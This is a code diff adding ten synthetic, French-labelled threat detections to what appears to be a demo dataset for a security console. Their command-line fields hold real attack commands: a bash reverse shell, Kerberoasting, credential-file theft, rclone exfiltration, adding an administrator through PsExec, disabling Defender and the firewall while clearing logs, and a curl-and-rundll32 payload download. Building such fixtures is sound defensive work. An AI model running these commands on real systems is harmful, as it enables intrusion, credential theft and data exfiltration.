@@ -268,6 +268,239 @@ const SCENARIOS: Scenario[] = [
     },
     mitigations: [{ action: 'kill', status: 'success', at: day(9, 2, 19) }],
     storyline: 'SL-DEMO-BBB2'
+  },
+  // ── Scénarios supplémentaires : une famille de menace chacun (synthétiques) ──
+  {
+    id: '1900000000000000010',
+    name: 'Shell inversé sur serveur Linux',
+    classification: 'Malware',
+    confidence: 'malicious',
+    severity: 'High',
+    at: day(18, 3, 41),
+    host: 'LAB-LNX-004',
+    user: 'www-data',
+    ip: '198.51.100.40',
+    os: 'Ubuntu 24.04 LTS',
+    parent: { name: 'nginx', path: '/usr/sbin/nginx', pid: 812 },
+    proc: {
+      name: 'bash',
+      path: '/usr/bin/bash',
+      pid: 30411,
+      cmd: 'bash -i >& /dev/tcp/203.0.113.66/4444 0>&1',
+      signed: false
+    },
+    mitigations: [{ action: 'kill', status: 'success', at: day(18, 3, 41) }]
+  },
+  {
+    id: '1900000000000000011',
+    name: 'Kerberoasting avec Rubeus',
+    classification: 'Hacktool',
+    confidence: 'malicious',
+    severity: 'High',
+    at: day(19, 14, 5),
+    host: 'LAB-WS-044',
+    user: 'LAB\\demo.user20',
+    ip: '192.0.2.44',
+    os: 'Windows 11 Enterprise',
+    proc: {
+      name: 'Rubeus.exe',
+      path: 'C:\\Users\\Public\\Rubeus.exe',
+      pid: 7710,
+      cmd: 'Rubeus.exe kerberoast /outfile:C:\\Users\\Public\\h.txt',
+      signed: false
+    },
+    file: 'C:\\Users\\Public\\Rubeus.exe',
+    mitigations: [
+      { action: 'kill', status: 'success', at: day(19, 14, 5) },
+      { action: 'quarantine', status: 'success', at: day(19, 14, 6) }
+    ]
+  },
+  {
+    id: '1900000000000000012',
+    name: 'Web shell sur serveur IIS',
+    classification: 'Exploit',
+    confidence: 'malicious',
+    severity: 'Critical',
+    at: day(20, 22, 12),
+    host: 'LAB-SRV-007',
+    user: 'IIS APPPOOL\\DefaultAppPool',
+    ip: '203.0.113.7',
+    os: 'Windows Server 2019',
+    parent: { name: 'w3wp.exe', path: 'C:\\Windows\\System32\\inetsrv\\w3wp.exe', pid: 2240 },
+    proc: {
+      name: 'cmd.exe',
+      path: 'C:\\Windows\\System32\\cmd.exe',
+      pid: 6620,
+      cmd: 'cmd.exe /c whoami & net user & ipconfig /all',
+      signed: true,
+      publisher: 'Microsoft Windows'
+    },
+    file: 'C:\\inetpub\\wwwroot\\aspnet_client\\shell.aspx',
+    mitigations: [{ action: 'kill', status: 'success', at: day(20, 22, 12) }]
+  },
+  {
+    id: '1900000000000000013',
+    name: 'Exfiltration vers un stockage cloud (rclone)',
+    classification: 'Suspicious',
+    confidence: 'suspicious',
+    severity: 'Medium',
+    at: day(21, 1, 33),
+    host: 'LAB-SRV-002',
+    user: 'LAB\\svc.demo',
+    ip: '203.0.113.5',
+    os: 'Windows Server 2022',
+    proc: {
+      name: 'rclone.exe',
+      path: 'C:\\ProgramData\\rclone.exe',
+      pid: 8812,
+      cmd: 'rclone.exe copy D:\\Partage\\Finance remote:lab-bucket --transfers 16',
+      signed: false
+    },
+    children: [
+      {
+        name: '7z.exe',
+        path: 'C:\\ProgramData\\7z.exe',
+        pid: 8820,
+        ppid: 8812,
+        cmd: '7z.exe a -pLab2026 C:\\ProgramData\\f.7z D:\\Partage\\Finance'
+      }
+    ],
+    mitigations: [{ action: 'kill', status: 'success', at: day(21, 1, 34) }]
+  },
+  {
+    id: '1900000000000000014',
+    name: 'Outil de prise en main à distance installé par l’utilisateur',
+    classification: 'PUA',
+    confidence: 'suspicious',
+    severity: 'Low',
+    at: day(22, 10, 2),
+    host: 'LAB-WS-051',
+    user: 'LAB\\demo.user21',
+    ip: '192.0.2.51',
+    os: 'Windows 10 Enterprise',
+    proc: {
+      name: 'AnyDesk.exe',
+      path: 'C:\\Users\\demo.user21\\Downloads\\AnyDesk.exe',
+      pid: 4410,
+      cmd: '"C:\\Users\\demo.user21\\Downloads\\AnyDesk.exe" --install',
+      signed: true,
+      publisher: 'Synthetic Publisher'
+    },
+    mitigations: []
+  },
+  {
+    id: '1900000000000000015',
+    name: 'Mineur de cryptomonnaie sur serveur',
+    classification: 'Miner',
+    confidence: 'malicious',
+    severity: 'Medium',
+    at: day(23, 4, 50),
+    host: 'LAB-LNX-009',
+    user: 'deploy',
+    ip: '198.51.100.90',
+    os: 'Debian 12',
+    proc: {
+      name: 'xmrig',
+      path: '/tmp/.x/xmrig',
+      pid: 51200,
+      cmd: '/tmp/.x/xmrig -o stratum+tcp://pool.example.test:3333 --donate-level 1',
+      signed: false
+    },
+    file: '/tmp/.x/xmrig',
+    mitigations: [
+      { action: 'kill', status: 'success', at: day(23, 4, 50) },
+      { action: 'quarantine', status: 'success', at: day(23, 4, 51) }
+    ]
+  },
+  {
+    id: '1900000000000000016',
+    name: 'Voleur d’informations ciblant les navigateurs',
+    classification: 'Infostealer',
+    confidence: 'malicious',
+    severity: 'High',
+    at: day(24, 16, 27),
+    host: 'LAB-WS-060',
+    user: 'LAB\\demo.user22',
+    ip: '192.0.2.60',
+    os: 'Windows 11 Enterprise',
+    proc: {
+      name: 'setup_free.exe',
+      path: 'C:\\Users\\demo.user22\\Downloads\\setup_free.exe',
+      pid: 9930,
+      cmd: 'cmd /c copy "%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Login Data" %TEMP%\\ld.db',
+      signed: false
+    },
+    file: 'C:\\Users\\demo.user22\\Downloads\\setup_free.exe',
+    mitigations: [
+      { action: 'kill', status: 'success', at: day(24, 16, 27) },
+      { action: 'quarantine', status: 'success', at: day(24, 16, 28) }
+    ]
+  },
+  {
+    id: '1900000000000000017',
+    name: 'Mouvement latéral via PsExec',
+    classification: 'Malware',
+    confidence: 'suspicious',
+    severity: 'High',
+    at: day(25, 2, 8),
+    host: 'LAB-WS-044',
+    user: 'LAB\\demo.user20',
+    ip: '192.0.2.44',
+    os: 'Windows 11 Enterprise',
+    proc: {
+      name: 'PsExec64.exe',
+      path: 'C:\\Users\\Public\\PsExec64.exe',
+      pid: 7790,
+      cmd: 'PsExec64.exe \\\\LAB-SRV-002 -accepteula -s cmd.exe /c "net localgroup administrators lab.support /add"',
+      signed: true,
+      publisher: 'Synthetic Publisher'
+    },
+    mitigations: [{ action: 'kill', status: 'success', at: day(25, 2, 8) }]
+  },
+  {
+    id: '1900000000000000018',
+    name: 'Tentative de neutralisation des protections',
+    classification: 'Malware',
+    confidence: 'malicious',
+    severity: 'High',
+    at: day(26, 23, 15),
+    host: 'LAB-SRV-002',
+    user: 'LAB\\svc.demo',
+    ip: '203.0.113.5',
+    os: 'Windows Server 2022',
+    proc: {
+      name: 'powershell.exe',
+      path: 'C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe',
+      pid: 9300,
+      cmd: 'powershell -c "Add-MpPreference -ExclusionPath C:\\ProgramData; netsh advfirewall set allprofiles state off; wevtutil cl Security"',
+      signed: true,
+      publisher: 'Microsoft Windows'
+    },
+    mitigations: [{ action: 'kill', status: 'success', at: day(26, 23, 15) }],
+    storyline: 'SL-DEMO-BBB2'
+  },
+  {
+    id: '1900000000000000019',
+    name: 'Raccourci piégé dans une image disque reçue par courriel',
+    classification: 'Malware',
+    confidence: 'malicious',
+    severity: 'Medium',
+    at: day(27, 9, 40),
+    host: 'LAB-WS-070',
+    user: 'LAB\\demo.user23',
+    ip: '192.0.2.70',
+    os: 'Windows 11 Enterprise',
+    parent: { name: 'explorer.exe', path: 'C:\\Windows\\explorer.exe', pid: 3100 },
+    proc: {
+      name: 'cmd.exe',
+      path: 'C:\\Windows\\System32\\cmd.exe',
+      pid: 6110,
+      cmd: 'cmd.exe /c E:\\Facture_2026.lnk & curl -o %TEMP%\\u.dll https://cdn.example.test/u.dll & rundll32 %TEMP%\\u.dll,Start',
+      signed: true,
+      publisher: 'Microsoft Windows'
+    },
+    file: 'C:\\Users\\demo.user23\\Downloads\\Facture_2026.iso',
+    mitigations: [{ action: 'kill', status: 'success', at: day(27, 9, 40) }]
   }
 ];
 
